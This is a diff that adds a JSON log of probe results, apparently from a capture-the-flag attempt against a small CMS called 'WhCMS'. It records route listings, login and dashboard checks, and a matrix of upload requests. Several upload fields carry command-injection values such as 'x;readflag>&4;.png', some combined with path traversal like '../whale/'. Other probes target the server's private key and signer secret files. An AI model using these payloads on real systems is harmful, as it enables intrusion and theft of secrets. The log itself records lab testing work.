@@ -1,0 +1,2194 @@
+{
+  "loadError": null,
+  "routeSummary": [
+    {
+      "path": "/",
+      "methods": {
+        "get": true
+      },
+      "stack": 1
+    },
+    {
+      "path": "/post/:id",
+      "methods": {
+        "get": true
+      },
+      "stack": 1
+    },
+    {
+      "path": "/login",
+      "methods": {
+        "get": true
+      },
+      "stack": 1
+    },
+    {
+      "path": "/logout",
+      "methods": {
+        "get": true
+      },
+      "stack": 1
+    },
+    {
+      "path": "/dashboard",
+      "methods": {
+        "get": true
+      },
+      "stack": 2
+    },
+    {
+      "path": "/upload",
+      "methods": {
+        "post": true
+      },
+      "stack": 3
+    },
+    {
+      "path": "/dashboard/posts",
+      "methods": {
+        "post": true
+      },
+      "stack": 2
+    },
+    {
+      "path": "/public-key",
+      "methods": {
+        "get": true
+      },
+      "stack": 1
+    }
+  ],
+  "runs": [
+    {
+      "label": "dashboard unauth",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/login"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "dashboard reader",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/login"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "dashboard whale",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/login"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "login empty whale",
+      "missing": true
+    },
+    {
+      "label": "login reader good",
+      "missing": true
+    },
+    {
+      "label": "public key",
+      "statusCode": 200,
+      "events": [
+        [
+          "sendFile",
+          "/snapshot/chal/config/uov_public.bin"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "upload reader",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/login"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "upload whale cmd",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/login"
+        ]
+      ],
+      "finalUser": null,
+      "startIndex": 0
+    },
+    {
+      "label": "dashboard reader handler-only",
+      "statusCode": 200,
+      "events": [
+        [
+          "next-error",
+          "TypeError: Cannot read properties of undefined (reading 'slice')\n    at /snapshot/chal/src/server.js\n    at Array.map (<anonymous>)\n    at /snapshot/chal/src/server.js\n    at async next (/work/solve/attempt-codex-07/login_session_concolic_probe.js:311:50)\n    at async invokeRoute (/work/solve/attempt-codex-07/login_session_concolic_probe.js:316:3)\n    at async /work/solve/attempt-codex-07/login_session_concolic_probe.js:372:16"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 1
+    },
+    {
+      "label": "dashboard whale handler-only",
+      "statusCode": 200,
+      "events": [
+        [
+          "next-error",
+          "TypeError: Cannot read properties of undefined (reading 'slice')\n    at /snapshot/chal/src/server.js\n    at Array.map (<anonymous>)\n    at /snapshot/chal/src/server.js\n    at async next (/work/solve/attempt-codex-07/login_session_concolic_probe.js:311:50)\n    at async invokeRoute (/work/solve/attempt-codex-07/login_session_concolic_probe.js:316:3)\n    at async /work/solve/attempt-codex-07/login_session_concolic_probe.js:372:16"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 1
+    },
+    {
+      "label": "upload reader handler-only",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload whale handler-only",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "posts reader handler-only",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Post - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Rejected content</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 1
+    }
+  ],
+  "appRuns": [
+    {
+      "label": "app dashboard unauth",
+      "statusCode": 200,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "redirect",
+          "/login"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app dashboard reader",
+      "statusCode": 200,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "redirect",
+          "/login"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app dashboard whale",
+      "statusCode": 200,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "redirect",
+          "/login"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app public key",
+      "statusCode": 200,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "sendFile",
+          "/snapshot/chal/config/uov_public.bin"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app upload whale",
+      "statusCode": 200,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "redirect",
+          "/login"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app login reader good query",
+      "statusCode": 200,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "cookie",
+          "sid",
+          "2a4a76b9a7f82296c1f13fe1f5ccaa9987760d64f76bdb0b",
+          {
+            "httpOnly": true,
+            "sameSite": "lax"
+          }
+        ],
+        [
+          "redirect",
+          "/dashboard"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app login whale empty query",
+      "statusCode": 200,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "setHeader",
+          "Content-Type",
+          "text/html; charset=utf-8"
+        ],
+        [
+          "send",
+          "<form action=\"/login\"></form>\n"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app login whale role query",
+      "statusCode": 200,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "setHeader",
+          "Content-Type",
+          "text/html; charset=utf-8"
+        ],
+        [
+          "send",
+          "<form action=\"/login\"></form>\n"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app asset style",
+      "statusCode": 500,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "status",
+          500
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Error - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/\">Announcements</a><a href=\"/login\">Sign in</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Server error</h1></section></main>\n</body>\n</html>"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app asset dotdot login",
+      "statusCode": 500,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "status",
+          500
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Error - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/\">Announcements</a><a href=\"/login\">Sign in</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Server error</h1></section></main>\n</body>\n</html>"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app asset enc dotdot login",
+      "statusCode": 500,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "status",
+          500
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Error - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/\">Announcements</a><a href=\"/login\">Sign in</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Server error</h1></section></main>\n</body>\n</html>"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app asset signer secret",
+      "statusCode": 500,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "status",
+          500
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Error - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/\">Announcements</a><a href=\"/login\">Sign in</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Server error</h1></section></main>\n</body>\n</html>"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app asset private key",
+      "statusCode": 500,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "status",
+          500
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Error - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/\">Announcements</a><a href=\"/login\">Sign in</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Server error</h1></section></main>\n</body>\n</html>"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    },
+    {
+      "label": "app asset double encoded secret",
+      "statusCode": 500,
+      "events": [
+        [
+          "on",
+          "finish",
+          "[fn]"
+        ],
+        [
+          "status",
+          500
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Error - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/\">Announcements</a><a href=\"/login\">Sign in</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Server error</h1></section></main>\n</body>\n</html>"
+        ],
+        [
+          "timeout"
+        ]
+      ],
+      "finalUser": null,
+      "cookies": {}
+    }
+  ],
+  "uploadMatrix": [
+    {
+      "label": "upload body 0 {}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 1 {\"folder\":\"abc\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 2 {\"username\":\"abc\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 3 {\"name\":\"abc\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 4 {\"album\":\"abc\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 5 {\"dir\":\"abc\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 6 {\"path\":\"abc\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 7 {\"folderName\":\"abc\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 8 {\"title\":\"abc\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 9 {\"folder\":\"x.png\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 10 {\"username\":\"x.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 11 {\"folder\":\"x;readflag>&4;.png\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 12 {\"username\":\"x;readflag>&4;.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 13 {\"username\":\"../whale/x;readflag>&4;.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 14 {\"username\":\"..%2fwhale%2fx;readflag>&4;.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 15 {\"username\":\"a/../../whale/x;readflag>&4;.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 16 {\"username\":\"/app/uploads/whale/x;readflag>&4;.png\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 17 {\"username\":\"..\\\\whale\\\\x;readflag>&4;.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 18 {\"name\":\"x;readflag>&4;.png\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "upload body 19 {\"album\":\"x;readflag>&4;.png\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 1,
+        "username": "whale",
+        "role": "admin"
+      },
+      "startIndex": 2
+    }
+  ],
+  "uploadTraversalMatrix": [
+    {
+      "label": "reader upload traversal 0 {\"username\":\"abc\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "reader upload traversal 1 {\"username\":\"x;readflag>&4;.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "reader upload traversal 2 {\"username\":\"../whale/x;readflag>&4;.png\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "reader upload traversal 3 {\"username\":\"a/../../whale/x;readflag>&4;.png\"}",
+      "statusCode": 400,
+      "events": [
+        [
+          "status",
+          400
+        ],
+        [
+          "send",
+          "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>Upload - WhCMS</title>\n  <link rel=\"stylesheet\" href=\"/assets/style.css\">\n</head>\n<body>\n  <header class=\"topbar\">\n    <a class=\"brand\" href=\"/\">WhCMS</a>\n    <nav><a href=\"/dashboard\">Dashboard</a><a href=\"/logout\">Sign out</a></nav>\n  </header>\n  <main class=\"shell\"><section class=\"panel\"><h1>Invalid folder</h1></section></main>\n</body>\n</html>"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    },
+    {
+      "label": "reader upload traversal 4 {\"username\":\"..%2fwhale%2fx;readflag>&4;.png\"}",
+      "statusCode": 200,
+      "events": [
+        [
+          "redirect",
+          "/dashboard"
+        ]
+      ],
+      "finalUser": {
+        "id": 2,
+        "username": "reader",
+        "role": "member"
+      },
+      "startIndex": 2
+    },
+    {
